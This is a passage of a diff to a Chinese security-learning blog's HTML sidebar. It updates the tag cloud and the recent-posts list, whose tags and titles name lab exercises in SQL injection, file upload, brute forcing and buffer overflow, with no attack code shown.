href="/tags/SQL%E6%B3%A8%E5%85%A5/" rel="tag">SQL注入</a></li><li class="tag-list-item"><a class="tag-list-link" href="/tags/Session/" rel="tag">Session</a></li><li class="tag-list-item"><a class="tag-list-link" href="/tags/Webshell/" rel="tag">Webshell</a></li><li class="tag-list-item"><a class="tag-list-link" href="/tags/Wireshark/" rel="tag">Wireshark</a></li><li class="tag-list-item"><a class="tag-list-link" href="/tags/ZoomEye/" rel="tag">ZoomEye</a></li><li class="tag-list-item"><a class="tag-list-link" href="/tags/curl/" rel="tag">curl</a></li><li class="tag-list-item"><a class="tag-list-link" href="/tags/getimagesize/" rel="tag">getimagesize</a></li><li class="tag-list-item"><a class="tag-list-link" href="/tags/information-schema/" rel="tag">information_schema</a></li><li class="tag-list-item"><a class="tag-list-link" href="/tags/msfvenom/" rel="tag">msfvenom</a></li><li class="tag-list-item"><a class="tag-list-link" href="/tags/searchsploit/" rel="tag">searchsploit</a></li><li class="tag-list-item"><a class="tag-list-link" href="/tags/union-select/" rel="tag">union select</a></li><li class="tag-list-item"><a class="tag-list-link" href="/tags/vsftpd/" rel="tag">vsftpd</a></li><li class="tag-list-item"><a class="tag-list-link" href="/tags/%E4%B8%80%E5%8F%A5%E8%AF%9D%E6%9C%A8%E9%A9%AC/" rel="tag">一句话木马</a></li><li class="tag-list-item"><a class="tag-list-link" href="/tags/%E4%B8%BB%E5%8A%A8%E6%89%AB%E6%8F%8F/" rel="tag">主动扫描</a></li><li class="tag-list-item"><a class="tag-list-link" href="/tags/%E5%89%8D%E7%AB%AF%E6%A0%A1%E9%AA%8C/" rel="tag">前端校验</a></li><li class="tag-list-item"><a class="tag-list-link" href="/tags/%E5%8F%8D%E5%BC%B9%E8%BF%9E%E6%8E%A5/" rel="tag">反弹连接</a></li><li class="tag-list-item"><a class="tag-list-link" href="/tags/%E5%91%BD%E4%BB%A4%E6%89%A7%E8%A1%8C/" rel="tag">命令执行</a></li><li class="tag-list-item"><a class="tag-list-link" href="/tags/%E5%9B%BE%E7%89%87%E9%A9%AC/" rel="tag">图片马</a></li><li class="tag-list-item"><a class="tag-list-link" href="/tags/%E5%AD%90%E5%9F%9F%E5%90%8D/" rel="tag">子域名</a></li><li class="tag-list-item"><a class="tag-list-link" href="/tags/%E5%AD%97%E5%85%B8/" rel="tag">字典</a></li><li class="tag-list-item"><a class="tag-list-link" href="/tags/%E5%AD%97%E7%AC%A6%E5%9E%8B/" rel="tag">字符型</a></li><li class="tag-list-item"><a class="tag-list-link" href="/tags/%E5%AE%A2%E6%88%B7%E7%AB%AF%E9%AA%8C%E8%AF%81/" rel="tag">客户端验证</a></li><li class="tag-list-item"><a class="tag-list-link" href="/tags/%E6%8A%93%E5%8C%85/" rel="tag">抓包</a></li><li class="tag-list-item"><a class="tag-list-link" href="/tags/%E6%96%87%E4%BB%B6%E4%B8%8A%E4%BC%A0/" rel="tag">文件上传</a></li><li class="tag-list-item"><a class="tag-list-link" href="/tags/%E6%9A%B4%E5%8A%9B%E7%A0%B4%E8%A7%A3/" rel="tag">暴力破解</a></li><li class="tag-list-item"><a class="tag-list-link" href="/tags/%E6%B5%81%E9%87%8F%E5%88%86%E6%9E%90/" rel="tag">流量分析</a></li><li class="tag-list-item"><a class="tag-list-link" href="/tags/%E6%B5%8B%E8%AF%95/" rel="tag">测试</a></li><li class="tag-list-item"><a class="tag-list-link" href="/tags/%E6%BC%8F%E6%B4%9E%E6%89%AB%E6%8F%8F/" rel="tag">漏洞扫描</a></li><li class="tag-list-item"><a class="tag-list-link" href="/tags/%E7%AD%89%E4%BF%9D2-0/" rel="tag">等保2.0</a></li><li class="tag-list-item"><a class="tag-list-link" href="/tags/%E7%BC%93%E5%86%B2%E5%8C%BA%E6%BA%A2%E5%87%BA/" rel="tag">缓冲区溢出</a></li><li class="tag-list-item"><a class="tag-list-link" href="/tags/%E8%9A%81%E5%89%91/" rel="tag">蚁剑</a></li><li class="tag-list-item"><a class="tag-list-link" href="/tags/%E8%A2%AB%E5%8A%A8%E6%89%AB%E6%8F%8F/" rel="tag">被动扫描</a></li><li class="tag-list-item"><a class="tag-list-link" href="/tags/%E8%BF%9C%E7%A8%8B%E6%8E%A7%E5%88%B6/" rel="tag">远程控制</a></li><li class="tag-list-item"><a class="tag-list-link" href="/tags/%E9%AA%8C%E8%AF%81%E7%A0%81/" rel="tag">验证码</a></li></ul>
     </div>
   </div>
 
@@ -1083,7 +958,7 @@
   <div class="widget-wrap">
     <h3 class="widget-title">标签云</h3>
     <div class="widget tagcloud">
-      <a href="/tags/Easy-File-Sharing/" style="font-size: 10px;">Easy File Sharing</a> <a href="/tags/Exploit-DB/" style="font-size: 10px;">Exploit-DB</a> <a href="/tags/HTTP/" style="font-size: 10px;">HTTP</a> <a href="/tags/Hexo/" style="font-size: 10px;">Hexo</a> <a href="/tags/Kali/" style="font-size: 10px;">Kali</a> <a href="/tags/Metasploit/" style="font-size: 20px;">Metasploit</a> <a href="/tags/Meterpreter/" style="font-size: 15px;">Meterpreter</a> <a href="/tags/Nmap/" style="font-size: 15px;">Nmap</a> <a href="/tags/OSINT/" style="font-size: 10px;">OSINT</a> <a href="/tags/Pikachu/" style="font-size: 15px;">Pikachu</a> <a href="/tags/QQ/" style="font-size: 10px;">QQ</a> <a href="/tags/SEH/" style="font-size: 15px;">SEH</a> <a href="/tags/Session/" style="font-size: 10px;">Session</a> <a href="/tags/Webshell/" style="font-size: 10px;">Webshell</a> <a href="/tags/Wireshark/" style="font-size: 10px;">Wireshark</a> <a href="/tags/ZoomEye/" style="font-size: 10px;">ZoomEye</a> <a href="/tags/curl/" style="font-size: 10px;">curl</a> <a href="/tags/msfvenom/" style="font-size: 10px;">msfvenom</a> <a href="/tags/searchsploit/" style="font-size: 10px;">searchsploit</a> <a href="/tags/vsftpd/" style="font-size: 10px;">vsftpd</a> <a href="/tags/%E4%B8%80%E5%8F%A5%E8%AF%9D%E6%9C%A8%E9%A9%AC/" style="font-size: 10px;">一句话木马</a> <a href="/tags/%E4%B8%BB%E5%8A%A8%E6%89%AB%E6%8F%8F/" style="font-size: 10px;">主动扫描</a> <a href="/tags/%E5%8F%8D%E5%BC%B9%E8%BF%9E%E6%8E%A5/" style="font-size: 10px;">反弹连接</a> <a href="/tags/%E5%AD%90%E5%9F%9F%E5%90%8D/" style="font-size: 10px;">子域名</a> <a href="/tags/%E5%AE%A2%E6%88%B7%E7%AB%AF%E9%AA%8C%E8%AF%81/" style="font-size: 10px;">客户端验证</a> <a href="/tags/%E6%8A%93%E5%8C%85/" style="font-size: 10px;">抓包</a> <a href="/tags/%E6%9A%B4%E5%8A%9B%E7%A0%B4%E8%A7%A3/" style="font-size: 15px;">暴力破解</a> <a href="/tags/%E6%B5%81%E9%87%8F%E5%88%86%E6%9E%90/" style="font-size: 10px;">流量分析</a> <a href="/tags/%E6%B5%8B%E8%AF%95/" style="font-size: 10px;">测试</a> <a href="/tags/%E6%BC%8F%E6%B4%9E%E6%89%AB%E6%8F%8F/" style="font-size: 15px;">漏洞扫描</a> <a href="/tags/%E7%AD%89%E4%BF%9D2-0/" style="font-size: 10px;">等保2.0</a> <a href="/tags/%E7%BC%93%E5%86%B2%E5%8C%BA%E6%BA%A2%E5%87%BA/" style="font-size: 15px;">缓冲区溢出</a> <a href="/tags/%E8%9A%81%E5%89%91/" style="font-size: 10px;">蚁剑</a> <a href="/tags/%E8%A2%AB%E5%8A%A8%E6%89%AB%E6%8F%8F/" style="font-size: 10px;">被动扫描</a> <a href="/tags/%E8%BF%9C%E7%A8%8B%E6%8E%A7%E5%88%B6/" style="font-size: 10px;">远程控制</a> <a href="/tags/%E9%AA%8C%E8%AF%81%E7%A0%81/" style="font-size: 15px;">验证码</a>
+      <a href="/tags/Burp-Intruder/" style="font-size: 10px;">Burp Intruder</a> <a href="/tags/Burp-Repeater/" style="font-size: 10px;">Burp Repeater</a> <a href="/tags/Content-Type/" style="font-size: 10px;">Content-Type</a> <a href="/tags/Easy-File-Sharing/" style="font-size: 10px;">Easy File Sharing</a> <a href="/tags/Exploit-DB/" style="font-size: 10px;">Exploit-DB</a> <a href="/tags/HTTP/" style="font-size: 10px;">HTTP</a> <a href="/tags/Hexo/" style="font-size: 10px;">Hexo</a> <a href="/tags/Kali/" style="font-size: 10px;">Kali</a> <a href="/tags/Metasploit/" style="font-size: 16.67px;">Metasploit</a> <a href="/tags/Meterpreter/" style="font-size: 13.33px;">Meterpreter</a> <a href="/tags/Nmap/" style="font-size: 13.33px;">Nmap</a> <a href="/tags/OSINT/" style="font-size: 10px;">OSINT</a> <a href="/tags/Pikachu/" style="font-size: 20px;">Pikachu</a> <a href="/tags/QQ/" style="font-size: 10px;">QQ</a> <a href="/tags/SEH/" style="font-size: 13.33px;">SEH</a> <a href="/tags/SQL%E6%B3%A8%E5%85%A5/" style="font-size: 13.33px;">SQL注入</a> <a href="/tags/Session/" style="font-size: 10px;">Session</a> <a href="/tags/Webshell/" style="font-size: 10px;">Webshell</a> <a href="/tags/Wireshark/" style="font-size: 10px;">Wireshark</a> <a href="/tags/ZoomEye/" style="font-size: 10px;">ZoomEye</a> <a href="/tags/curl/" style="font-size: 10px;">curl</a> <a href="/tags/getimagesize/" style="font-size: 10px;">getimagesize</a> <a href="/tags/information-schema/" style="font-size: 10px;">information_schema</a> <a href="/tags/msfvenom/" style="font-size: 10px;">msfvenom</a> <a href="/tags/searchsploit/" style="font-size: 10px;">searchsploit</a> <a href="/tags/union-select/" style="font-size: 13.33px;">union select</a> <a href="/tags/vsftpd/" style="font-size: 10px;">vsftpd</a> <a href="/tags/%E4%B8%80%E5%8F%A5%E8%AF%9D%E6%9C%A8%E9%A9%AC/" style="font-size: 10px;">一句话木马</a> <a href="/tags/%E4%B8%BB%E5%8A%A8%E6%89%AB%E6%8F%8F/" style="font-size: 10px;">主动扫描</a> <a href="/tags/%E5%89%8D%E7%AB%AF%E6%A0%A1%E9%AA%8C/" style="font-size: 10px;">前端校验</a> <a href="/tags/%E5%8F%8D%E5%BC%B9%E8%BF%9E%E6%8E%A5/" style="font-size: 10px;">反弹连接</a> <a href="/tags/%E5%91%BD%E4%BB%A4%E6%89%A7%E8%A1%8C/" style="font-size: 10px;">命令执行</a> <a href="/tags/%E5%9B%BE%E7%89%87%E9%A9%AC/" style="font-size: 10px;">图片马</a> <a href="/tags/%E5%AD%90%E5%9F%9F%E5%90%8D/" style="font-size: 10px;">子域名</a> <a href="/tags/%E5%AD%97%E5%85%B8/" style="font-size: 10px;">字典</a> <a href="/tags/%E5%AD%97%E7%AC%A6%E5%9E%8B/" style="font-size: 10px;">字符型</a> <a href="/tags/%E5%AE%A2%E6%88%B7%E7%AB%AF%E9%AA%8C%E8%AF%81/" style="font-size: 10px;">客户端验证</a> <a href="/tags/%E6%8A%93%E5%8C%85/" style="font-size: 10px;">抓包</a> <a href="/tags/%E6%96%87%E4%BB%B6%E4%B8%8A%E4%BC%A0/" style="font-size: 16.67px;">文件上传</a> <a href="/tags/%E6%9A%B4%E5%8A%9B%E7%A0%B4%E8%A7%A3/" style="font-size: 16.67px;">暴力破解</a> <a href="/tags/%E6%B5%81%E9%87%8F%E5%88%86%E6%9E%90/" style="font-size: 10px;">流量分析</a> <a href="/tags/%E6%B5%8B%E8%AF%95/" style="font-size: 10px;">测试</a> <a href="/tags/%E6%BC%8F%E6%B4%9E%E6%89%AB%E6%8F%8F/" style="font-size: 13.33px;">漏洞扫描</a> <a href="/tags/%E7%AD%89%E4%BF%9D2-0/" style="font-size: 10px;">等保2.0</a> <a href="/tags/%E7%BC%93%E5%86%B2%E5%8C%BA%E6%BA%A2%E5%87%BA/" style="font-size: 13.33px;">缓冲区溢出</a> <a href="/tags/%E8%9A%81%E5%89%91/" style="font-size: 10px;">蚁剑</a> <a href="/tags/%E8%A2%AB%E5%8A%A8%E6%89%AB%E6%8F%8F/" style="font-size: 10px;">被动扫描</a> <a href="/tags/%E8%BF%9C%E7%A8%8B%E6%8E%A7%E5%88%B6/" style="font-size: 10px;">远程控制</a> <a href="/tags/%E9%AA%8C%E8%AF%81%E7%A0%81/" style="font-size: 13.33px;">验证码</a>
     </div>
   </div>
 
@@ -1105,23 +980,23 @@
       <ul>
         
           <li>
-            <a href="/2026/12/03/hello-world/">Hello World</a>
+            <a href="/2026/12/05/Pikachu-SQL%E6%B3%A8%E5%85%A5-%E5%AD%97%E7%AC%A6%E5%9E%8B/">Pikachu SQL 注入（字符型）</a>
           </li>
         
           <li>
-            <a href="/2026/11/12/%E8%BF%9C%E7%A8%8B%E6%8E%A7%E5%88%B6%E4%B8%8EWebshell-%E5%8F%8D%E5%BC%B9%E6%9C%A8%E9%A9%AC%E4%B8%8E%E4%B8%80%E5%8F%A5%E8%AF%9D%E6%9C%A8%E9%A9%AC/">远程控制与 Webshell-反弹木马与一句话木马</a>
+            <a href="/2026/12/05/Pikachu-SQL%E6%B3%A8%E5%85%A5-%E6%95%B0%E5%AD%97%E5%9E%8B/">Pikachu SQL 注入（数字型）</a>
           </li>
         
           <li>
-            <a href="/2026/11/10/EasyFileSharing-%E6%BA%A2%E5%87%BA%E5%88%A9%E7%94%A8%E4%B8%8EMeterpreter%E4%BC%9A%E8%AF%9D%E5%BB%BA%E7%AB%8B/">EasyFileSharing-溢出利用与 Meterpreter 会话建立</a>
+            <a href="/2026/12/05/Pikachu-%E5%9F%BA%E4%BA%8E%E8%A1%A8%E5%8D%95%E7%9A%84%E6%9A%B4%E5%8A%9B%E7%A0%B4%E8%A7%A3/">Pikachu 基于表单的暴力破解</a>
           </li>
         
           <li>
-            <a href="/2026/11/09/EasyFileSharing-%E7%BC%93%E5%86%B2%E5%8C%BA%E6%BA%A2%E5%87%BA%E6%BC%8F%E6%B4%9E%E7%9A%84%E6%89%AB%E6%8F%8F%E5%AE%9A%E4%BD%8D%E4%B8%8E%E5%88%A9%E7%94%A8/">EasyFileSharing-缓冲区溢出漏洞的扫描定位与利用</a>
+            <a href="/2026/12/05/Pikachu-%E4%B8%8D%E5%AE%89%E5%85%A8%E6%96%87%E4%BB%B6%E4%B8%8A%E4%BC%A0-servercheck/">Pikachu 不安全文件上传（server check）</a>
           </li>
         
           <li>
-            <a href="/2026/11/04/Pikachu-%E9%AA%8C%E8%AF%81%E7%A0%81%E7%BB%95%E8%BF%87-on-client/">Pikachu 验证码绕过（on client）</a>
+            <a href="/2026/12/05/Pikachu-%E4%B8%8D%E5%AE%89%E5%85%A8%E6%96%87%E4%BB%B6%E4%B8%8A%E4%BC%A0-clientcheck/">Pikachu 不安全文件上传（client check）</a>
           </li>
         
       </ul>
